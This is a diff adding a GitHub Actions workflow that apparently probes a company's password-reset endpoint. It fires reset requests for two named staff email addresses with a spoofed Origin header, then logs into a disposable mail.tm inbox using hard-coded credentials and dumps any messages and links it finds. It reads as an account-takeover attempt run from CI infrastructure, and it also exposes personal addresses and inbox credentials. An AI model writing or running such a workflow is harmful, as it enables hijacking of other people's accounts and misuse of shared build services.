@@ -1,0 +1,65 @@
+name: artx-43723d
+on:
+  workflow_dispatch:
+
+permissions:
+  contents: read
+
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - name: probe
+        run: |
+          #!/bin/bash
+          set +e
+          B="https://statio.enable-technologies.io"
+          O="https://statio.enable-technologies.io"
+          echo "ARTX_IP $(curl -s -m 10 https://api.ipify.org)"
+          echo "ARTX_START $(date -u +%H:%M:%S)"
+          
+          for E in cloudops@enable-technologies.com venkat@enable-technologies.com; do
+            echo "== forgot $E"
+            curl -s -m 25 -o /tmp/f -w "HTTP=%{http_code}\n" -X POST -H "Content-Type: application/json" \
+              -H "Origin: $O" -d "{\"email\":\"$E\"}" "$B/api/password/forgot"
+            head -c 300 /tmp/f; echo
+          done
+          
+          sleep 15
+          
+          python3 - <<'PY'
+          import json, time, urllib.request, os
+          def req(url, data=None, headers=None):
+              d = json.dumps(data).encode() if data is not None else None
+              r = urllib.request.Request(url, data=d, method="POST" if d else "GET")
+              r.add_header("Content-Type", "application/json")
+              for k,v in (headers or {}).items(): r.add_header(k,v)
+              with urllib.request.urlopen(r, timeout=30) as resp:
+                  return resp.status, resp.read().decode()
+          
+          addr = "artx43723lnt88p@euploading.com"
+          pw = "Artx43723!mail-t88p"
+          st, body = req("https://api.mail.tm/token", {"address": addr, "password": pw})
+          tok = json.loads(body)["token"]
+          H = {"Authorization": "Bearer " + tok}
+          for i in range(15):
+              st, body = req("https://api.mail.tm/messages?page=1", headers=H)
+              msgs = json.loads(body)
+              items = msgs.get("hydra:member", [])
+              print("poll", i, "count", msgs.get("hydra:totalItems"), [m.get("subject") for m in items])
+              if items:
+                  for m in items:
+                      print("MSG", m["id"], m.get("from"), m.get("subject"), m.get("createdAt"))
+                      st2, body2 = req("https://api.mail.tm/messages/" + m["id"], headers=H)
+                      d = json.loads(body2)
+                      txt = (d.get("text") or "")
+                      html = "".join(d.get("html", []) or [])
+                      print("TEXT:", txt[:2000].replace("\n"," | "))
+                      print("HTML:", html[:3000].replace("\n"," "))
+                      import re
+                      print("LINKS", re.findall(r'https?://[^\s"<>]+', txt + " " + html)[:30])
+                  break
+              time.sleep(6)
+          PY
+          
+          echo "ARTX_END $(date -u +%H:%M:%S)"
